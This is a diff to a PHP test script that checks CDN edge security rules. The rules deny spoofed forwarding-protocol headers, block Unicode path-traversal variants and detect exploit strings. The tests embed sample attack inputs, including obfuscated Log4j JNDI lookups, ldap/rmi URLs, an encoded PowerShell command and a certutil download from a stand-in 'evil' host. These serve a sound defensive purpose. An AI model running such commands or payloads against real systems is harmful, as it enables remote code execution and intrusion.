@@ -450,6 +450,43 @@ ext_check('CDN 边缘校验 X-Forwarded-Proto 非法协议值并聚合到已有�
 		&& preg_match($cdnPortRe, '65536') === 0
 		&& preg_match($cdnPortRe, 'abc') === 0
 		&& preg_match($cdnPortRe, '443,evil') === 0);
+	$cdnOrigProto = isset($edgeChains['secpreset_cdn_poison_xorigproto_v1']) ? $edgeChains['secpreset_cdn_poison_xorigproto_v1'] : null;
+	ext_check('CDN 边缘拒绝 X-Original-Proto 协议覆盖污染头',
+		is_array($cdnOrigProto) && $cdnOrigProto['table'] === '!sec_cdn_edge'
+		&& $cdnOrigProto['arr']['action'] === 'deny'
+		&& $cdnOrigProto['models']['acl_header']['header'] === 'X-Original-Proto'
+		&& intval($cdnOrigProto['models']['acl_header']['regex']) === 1
+		&& $cdnOrigProto['models']['acl_header']['val'] === '.*');
+	$cdnXscheme = isset($edgeChains['secpreset_cdn_poison_xscheme_v1']) ? $edgeChains['secpreset_cdn_poison_xscheme_v1'] : null;
+	$cdnSchemeRe = is_array($cdnXscheme) && isset($cdnXscheme['models']['acl_header#allow']['val'])
+		? '~' . $cdnXscheme['models']['acl_header#allow']['val'] . '~i' : '';
+	ext_check('CDN 边缘校验 X-Forwarded-Scheme 非法协议污染（缺头放行）',
+		is_array($cdnXscheme) && $cdnXscheme['table'] === '!sec_cdn_edge'
+		&& $cdnXscheme['arr']['action'] === 'deny'
+		&& isset($cdnXscheme['models']['acl_header#present'], $cdnXscheme['models']['acl_header#allow'])
+		&& $cdnXscheme['models']['acl_header#present']['header'] === 'X-Forwarded-Scheme'
+		&& $cdnXscheme['models']['acl_header#allow']['header'] === 'X-Forwarded-Scheme'
+		&& intval($cdnXscheme['models']['acl_header#allow']['revers']) === 1
+		&& $cdnSchemeRe !== ''
+		&& preg_match($cdnSchemeRe, 'https') === 1
+		&& preg_match($cdnSchemeRe, 'https,http') === 1
+		&& preg_match($cdnSchemeRe, 'javascript') === 0);
+	$cdnXssl = isset($edgeChains['secpreset_cdn_poison_xssl_v1']) ? $edgeChains['secpreset_cdn_poison_xssl_v1'] : null;
+	$cdnSslRe = is_array($cdnXssl) && isset($cdnXssl['models']['acl_header#allow']['val'])
+		? '~' . $cdnXssl['models']['acl_header#allow']['val'] . '~i' : '';
+	ext_check('CDN 边缘校验 X-Forwarded-Ssl 非法布尔污染（缺头放行）',
+		is_array($cdnXssl) && $cdnXssl['table'] === '!sec_cdn_edge'
+		&& $cdnXssl['arr']['action'] === 'deny'
+		&& isset($cdnXssl['models']['acl_header#present'], $cdnXssl['models']['acl_header#allow'])
+		&& $cdnXssl['models']['acl_header#present']['header'] === 'X-Forwarded-Ssl'
+		&& $cdnXssl['models']['acl_header#allow']['header'] === 'X-Forwarded-Ssl'
+		&& intval($cdnXssl['models']['acl_header#allow']['revers']) === 1
+		&& $cdnSslRe !== ''
+		&& preg_match($cdnSslRe, 'on') === 1
+		&& preg_match($cdnSslRe, 'off') === 1
+		&& preg_match($cdnSslRe, 'true') === 1
+		&& preg_match($cdnSslRe, 'on;evil') === 0
+		&& preg_match($cdnSslRe, 'javascript') === 0);
 	$cdnPaths = isset($edgeChains['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'])
 		? $edgeChains['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'] : '';
 	$cdnPathsRe = $cdnPaths !== '' ? '~' . $cdnPaths . '~i' : '';
@@ -500,6 +537,18 @@ ext_check('CDN 边缘路径规则拦截 IIS Unicode 分隔符编码',
 	&& preg_match($cdnPathsRe, '/%u002f') === 1
 	&& preg_match($cdnPathsRe, '/%u005c') === 1
 	&& preg_match($cdnPathsRe, '/%u2215') === 1
+	&& preg_match($cdnPathsRe, '/normal/file.txt') === 0);
+ext_check('CDN 边缘路径规则拦截 Unicode 点变体/全角反斜杠与字面反斜杠',
+	$cdnPathsRe !== ''
+	&& strpos($cdnPaths, '%e3%80%82') !== false
+	&& strpos($cdnPaths, '%ef%bd%a1') !== false
+	&& strpos($cdnPaths, '%e2%80%a4') !== false
+	&& strpos($cdnPaths, '%ef%b9%92') !== false
+	&& strpos($cdnPaths, '%ef%bc%bc') !== false
+	&& strpos($cdnPaths, '\\x5c') !== false
+	&& preg_match($cdnPathsRe, '/%e3%80%82') === 1
+	&& preg_match($cdnPathsRe, '/%ef%bc%bc') === 1
+	&& preg_match($cdnPathsRe, '/..\\admin') === 1
 	&& preg_match($cdnPathsRe, '/normal/file.txt') === 0);
 	$cdnUpload = isset($edgeChains['secpreset_cdn_upload_v1']) ? $edgeChains['secpreset_cdn_upload_v1'] : null;
 	$cdnUploadFile = is_array($cdnUpload) && isset($cdnUpload['models']['mark_post_file']['filename'])
@@ -629,6 +678,21 @@ ext_check('CDN 漏洞利用规则同步覆盖 SpEL/OGNL 表达式与 gopher/dict
 	&& preg_match($cdnExploitRe, 'dict://127.0.0.1:11211/stat') === 1
 	&& preg_match($cdnExploitRe, '#{normal}') === 0
 	&& preg_match($cdnExploitRe, 'normal-value') === 0);
+ext_check('CDN 漏洞利用规则同步覆盖 Log4j 混淆 Lookup/ldap-rmi SSRF/编码命令',
+	$cdnExploitVal !== ''
+	&& strpos($cdnExploitVal, 'lower:[a-z]') !== false
+	&& strpos($cdnExploitVal, '::-j') !== false
+	&& strpos($cdnExploitVal, 'ldap|ldaps|rmi|iiop') !== false
+	&& strpos($cdnExploitVal, 'urlcache') !== false
+	&& preg_match($cdnExploitRe, '${${lower:e}nv:FOO}') === 1
+	&& preg_match($cdnExploitRe, '${${upper:d}ns:53}') === 1
+	&& preg_match($cdnExploitRe, '${::-j}ndi:x') === 1
+	&& preg_match($cdnExploitRe, 'ldap://127.0.0.1:389/a') === 1
+	&& preg_match($cdnExploitRe, 'rmi://127.0.0.1:1099/x') === 1
+	&& preg_match($cdnExploitRe, 'powershell -enc SQBFAFgASQBFAFgA') === 1
+	&& preg_match($cdnExploitRe, 'certutil -urlcache -f http://evil/a') === 1
+	&& preg_match($cdnExploitRe, 'ldap-user') === 0
+	&& preg_match($cdnExploitRe, 'normal-value') === 0);
 	$respMount = null;
 	$respTable = false;
 	foreach ($GLOBALS['ext_edge_calls'] as $call) {
@@ -698,7 +762,7 @@ ext_check('CDN 全局响应链补充 HSTS 防明文降级劫持',
 	&& strpos($edgeHardChain['models']['mark_add_header#hsts']['val'], 'max-age=31536000') !== false
 	&& intval($edgeHardChain['models']['mark_add_header#hsts']['force']) === 0);
 	ext_check('CDN 边缘预设写入版本标记用于后续升级迁移',
-		isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v9']));
+		isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v10']));
 
 	/* 模拟旧版边缘链（缺版本标记、旧规则内容）：再次应用应 editChain 刷新并触发同步 */
 	unset($GLOBALS['ext_edge_state']['tables']['!sec_cdn_edge_meta']);
@@ -729,7 +793,7 @@ ext_check('CDN 全局响应链补充 HSTS 防明文降级劫持',
 		&& in_array('!sec_cdn_edge:secpreset_cdn_upload_v1', $editSeen, true)
 		&& in_array('!sec_cdn_edge_resp:secpreset_cdn_resp_hardening_v1', $editSeen, true)
 		&& strpos($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge']['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'], '%2e%2e') !== false
-		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v9'])
+		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v10'])
 		&& isset($rm['edge']['upload'], $rm['edge']['req_nocache'], $rm['edge']['exploit'], $rm['edge']['resp_hardening'])
 		&& count($rm['edge']) === 16
 		&& $syncMig === 1);
@@ -831,6 +895,12 @@ ext_check('安全页文案说明防屏蔽/抗劫持、HSTS 与 DNS 禁动态更�
 	&& strpos($tpl, 'HSTS') !== false
 	&& strpos($tpl, 'allow-update') !== false
 	&& strpos($tpl, 'Server') !== false);
+ext_check('安全页文案说明 CDN X-Forwarded-Scheme/Ssl 校验与 Log4j 混淆',
+	strpos($tpl, 'X-Forwarded-Scheme') !== false
+	&& strpos($tpl, 'X-Forwarded-Ssl') !== false
+	&& strpos($tpl, 'X-Original-Proto') !== false
+	&& strpos($tpl, '::-j') !== false
+	&& strpos($tpl, 'certutil') !== false);
 $bindApi = (string) @file_get_contents($web . '/framework/api/bind.api.php');
 ext_check('BIND 生成器接入预设渲染与在线应用（含校验/重载）',
 	strpos($bindApi, 'public function renderNamedConf') !== false
